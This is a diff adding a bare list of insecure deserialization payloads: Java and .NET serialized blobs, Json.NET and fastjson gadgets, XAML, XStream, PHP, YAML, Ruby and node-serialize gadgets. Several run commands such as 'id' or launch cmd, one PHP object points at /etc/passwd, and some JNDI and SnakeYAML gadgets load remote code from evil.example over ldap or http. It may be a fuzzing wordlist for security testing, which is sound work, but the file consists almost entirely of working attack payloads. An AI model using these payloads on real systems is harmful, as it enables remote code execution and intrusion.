@@ -1,0 +1,25 @@
+rO0ABXNyABdqYXZhLnV0aWwuUHJpb3JpdHlRdWV1ZZTaMLT7P4KxAwACSQAEc2l6ZUwACmNvbXBhcmF0b3J0
+rO0ABXNyADJzdW4ucmVmbGVjdC5hbm5vdGF0aW9uLkFubm90YXRpb25JbnZvY2F0aW9uSGFuZGxlclXK9Q8Vy36l
+rO0ABXNyABFqYXZhLnV0aWwuSGFzaE1hcAUH2sHDFmDRAwACRgAKbG9hZEZhY3RvckkACXRocmVzaG9sZHhw
+aced0005737200176a6176612e7574696c2e5072696f72697479517565756594da30b4fb3f82b103
+H4sIAAAAAAAAAJVSTWsUQRCtJGvMh4pBELwInrzN7mZ3Y8wehGBMFILE7Jo0eJCe6dpN44
+{"$type":"System.Windows.Data.ObjectDataProvider, PresentationFramework","MethodName":"Start","ObjectInstance":{"$type":"System.Diagnostics.Process, System"}}
+{"$type":"System.Configuration.Install.AssemblyInstaller, System.Configuration.Install","Path":"file:///c:/x.dll"}
+{"$type":"System.Activities.Presentation.WorkflowDesigner, System.Activities.Presentation","PropertyInspectorFontAndColorData":"<ResourceDictionary/>"}
+{"$type":"System.Security.Principal.WindowsIdentity, mscorlib","System.Security.ClaimsIdentity.actor":"AAEAAAD/////AQAAAAAAAAAMAgAAAF5NaWNyb3NvZnQ"}
+{"@type":"com.sun.rowset.JdbcRowSetImpl","dataSourceName":"ldap://evil.example/a","autoCommit":true}
+{"@type":"org.apache.xbean.propertyeditor.JndiConverter","AsText":"ldap://evil.example/a"}
+["ch.qos.logback.core.db.JNDIConnectionSource",{"jndiLocation":"ldap://evil.example/a"}]
+<ObjectDataProvider MethodName="Start" xmlns="http://schemas.microsoft.com/winfx/2006/xaml/presentation"><ObjectDataProvider.MethodParameters><System:String>cmd</System:String></ObjectDataProvider.MethodParameters></ObjectDataProvider>
+<java.util.PriorityQueue serialization="custom"><unserializable-parents/><java.util.PriorityQueue><default><size>2</size></default></java.util.PriorityQueue></java.util.PriorityQueue>
+<sorted-set><dynamic-proxy><interface>java.lang.Comparable</interface><handler class="java.beans.EventHandler"><target class="java.lang.ProcessBuilder"><command><string>id</string></command></target><action>start</action></handler></dynamic-proxy></sorted-set>
+O:8:"stdClass":1:{s:4:"file";s:11:"/etc/passwd";}
+a:1:{i:0;O:15:"Monolog\Handler":1:{s:9:"*handler";N;}}
+O:29:"Illuminate\Broadcasting\PendingBroadcast":2:{s:9:"*events";O:25:"Illuminate\Bus\Dispatcher":0:{}}
+!!python/object/apply:os.system ["id"]
+!!python/object/new:subprocess.Popen [["id"]]
+!!javax.script.ScriptEngineManager [!!java.net.URLClassLoader [[!!java.net.URL ["http://evil.example/"]]]]
+--- !ruby/object:Gem::Installer i: x
+{"rce":"_$$ND_FUNC$$_function(){require('child_process').exec('id')}()"}
+AAEAAAD/////AQAAAAAAAAAMAgAAAElTeXN0ZW0sIFZlcnNpb249NC4wLjAuMCwgQ3VsdHVyZT1uZXV0cmFs
+/wEyAAAAAAAAAAD/////AQAAAAAAAAAMAgAAAF5NaWNyb3NvZnQuUG93ZXJTaGVsbC5FZGl0b3I=
